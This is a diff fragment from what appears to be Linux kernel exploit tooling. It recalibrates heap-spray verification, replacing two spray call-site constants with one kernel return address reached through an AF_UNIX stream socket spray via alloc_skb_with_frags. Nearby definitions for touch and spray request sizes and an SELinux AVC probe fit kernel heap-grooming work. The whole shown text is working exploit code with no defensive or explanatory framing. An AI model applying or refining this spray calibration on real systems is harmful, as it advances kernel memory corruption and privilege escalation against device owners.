@@ -3720,8 +3720,11 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
     _verify_helpers = r'''#define TRACE_TOUCH_SITE_LOW21 0x1619e0UL
 #define TRACE_TOUCH_REQ 0x630ULL
 #define TRACE_SPRAY_REQ 2048ULL
-#define TRACE_SPRAY_SITE_A_LOW21 0xd32c0UL
-#define TRACE_SPRAY_SITE_B_LOW21 0xd3340UL
+/* __alloc_skb passes its own caller (_RET_IP_) as
+ * __kmalloc_track_caller's call_site.  The AF_UNIX stream spray reaches it
+ * through alloc_skb_with_frags, whose bl __alloc_skb return address is
+ * 0xffffffc0092d9730 (low21 0xd9730). */
+#define TRACE_SPRAY_SITE_LOW21 0xd9730UL
 
 #define AVC_PROBE_COMM "davcchk"
 #define AVC_TARGET_TCLASS 1u
@@ -3844,8 +3847,7 @@ static int trace_spray_verified(const unsigned char *b, size_t n,
                 unsigned long low = site & 0x1fffff;
 
                 if (ptr == want_ptr && req == TRACE_SPRAY_REQ &&
-                    (low == TRACE_SPRAY_SITE_A_LOW21 ||
-                     low == TRACE_SPRAY_SITE_B_LOW21))
+                    low == TRACE_SPRAY_SITE_LOW21)
                     return 1;
             }
             if (total < 4)
